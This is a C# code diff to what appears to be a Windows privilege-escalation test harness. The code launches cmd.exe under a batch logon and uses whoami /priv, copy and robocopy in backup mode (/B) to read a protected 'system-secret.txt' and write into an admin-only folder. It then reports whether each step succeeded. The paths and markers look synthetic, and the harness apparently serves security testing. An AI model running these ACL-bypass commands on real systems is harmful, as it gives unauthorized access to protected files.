@@ -607,31 +607,21 @@ internal static class Client
     {
         Emit($"RUNTIME={Environment.Version} RID={RuntimeInformation.RuntimeIdentifier}");
         Emit($"PRIVLAUNCH_BEGIN user={Environment.UserName} sid={selfSid} rounds={rounds} session={System.Diagnostics.Process.GetCurrentProcess().SessionId}");
-        string childOut = _outPath + ".batchp";
-        try { if (File.Exists(childOut)) File.Delete(childOut); } catch { }
         string cmdExe = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.System), "cmd.exe");
-        string cmdFile = Path.Combine(_root, "out", $"batch-child-{_train}.cmd");
         string whoamiProbe = Path.Combine(_root, "out", $"batch-token-{_train}.txt");
         string copyProbe = Path.Combine(_root, "out", $"batch-copy-{_train}.txt");
         string backupProbe = Path.Combine(_root, "out", $"batch-backup-{_train}.txt");
         string restoreProbe = Path.Combine(_root, "out", $"batch-restore-{_train}.txt");
         string restoreSource = Path.Combine(_root, "out", $"batch-restore-source-{_train}.txt");
         File.WriteAllText(restoreSource, "SYNTH-EOP416R3-BATCH-RESTORE-" + _train);
-        string batchCmd = string.Join("\r\n", new[]
-        {
-            "@echo off",
-            "whoami /user /priv /groups > \"" + whoamiProbe + "\" 2>&1",
-            "copy \"C:\\eop416r3\\protected\\system-secret.txt\" \"" + Path.Combine(_root, "out", $"batch-normalcopy-{_train}.txt") + "\" > \"" + copyProbe + "\" 2>&1",
-            "echo NORMALCOPY_EXIT=%ERRORLEVEL% >> \"" + copyProbe + "\"",
-            "robocopy \"C:\\eop416r3\\protected\" \"" + Path.Combine(_root, "out", $"batch-backup-{_train}") + "\" system-secret.txt /B /R:0 /W:0 /NP > \"" + backupProbe + "\" 2>&1",
-            "echo ROBOCOPY_EXIT=%ERRORLEVEL% >> \"" + backupProbe + "\"",
-            "robocopy \"" + Path.Combine(_root, "out") + "\" \"C:\\eop416r3\\protected\\admin-only\" batch-restore-source-" + _train + ".txt /B /R:0 /W:0 /NP > \"" + restoreProbe + "\" 2>&1",
-            "echo RESTORE_EXIT=%ERRORLEVEL% >> \"" + restoreProbe + "\"",
-            ""
-        });
-        File.WriteAllText(cmdFile, batchCmd);
-        string childArgs = "/c \"" + cmdFile + "\"";
-        Emit($"PRIVLAUNCH_ARGS cmdFile={cmdFile} childArgs={childArgs}");
+        string normalCopy = Path.Combine(_root, "out", $"batch-normalcopy-{_train}.txt");
+        string backupDir = Path.Combine(_root, "out", $"batch-backup-{_train}");
+        string inner = "whoami /user /priv /groups > \"" + whoamiProbe + "\" 2>&1" +
+            " & copy \"C:\\eop416r3\\protected\\system-secret.txt\" \"" + normalCopy + "\" > \"" + copyProbe + "\" 2>&1" +
+            " & robocopy \"C:\\eop416r3\\protected\" \"" + backupDir + "\" system-secret.txt /B /R:0 /W:0 /NP > \"" + backupProbe + "\" 2>&1" +
+            " & robocopy \"" + Path.Combine(_root, "out") + "\" \"C:\\eop416r3\\protected\\admin-only\" batch-restore-source-" + _train + ".txt /B /R:0 /W:0 /NP > \"" + restoreProbe + "\" 2>&1";
+        string childArgs = "/c \"" + inner + "\"";
+        Emit($"PRIVLAUNCH_ARGS cmdExe={cmdExe} childArgs={childArgs}");
         bool ok = Native.StartBatchLogonProcess(Environment.UserName, _password, cmdExe, childArgs, 30000, out int pid, out string detail);
         Emit($"PRIVLAUNCH ok={ok} pid={pid} detail={detail}");
         if (pid > 0)
@@ -655,9 +645,8 @@ internal static class Client
                 Emit("BATCH_PROBE_MISSING " + probe);
             }
         }
-        string normalCopy = Path.Combine(_root, "out", $"batch-normalcopy-{_train}.txt");
-        string backupCopy = Path.Combine(_root, "out", $"batch-backup-{_train}", "system-secret.txt");
-        Emit($"PRIVLAUNCH_RESULT normalCopyExists={File.Exists(normalCopy)} backupCopyExists={File.Exists(backupCopy)} restoreDestExists={File.Exists(Path.Combine(_root, "protected", "admin-only", $"batch-restore-source-{_train}.txt"))}");
+        string backupCopy = Path.Combine(backupDir, "system-secret.txt");
+        Emit($"PRIVLAUNCH_RESULT normalCopyExists={File.Exists(normalCopy)} backupCopyExists={File.Exists(backupCopy)} restoreDestExists={File.Exists(Path.Combine(_root, "protected", "admin-only", "batch-restore-source-" + _train + ".txt"))}");
     }
 
     private static string AdminPath() => Path.Combine(_root, "protected", "admin-secret.txt");
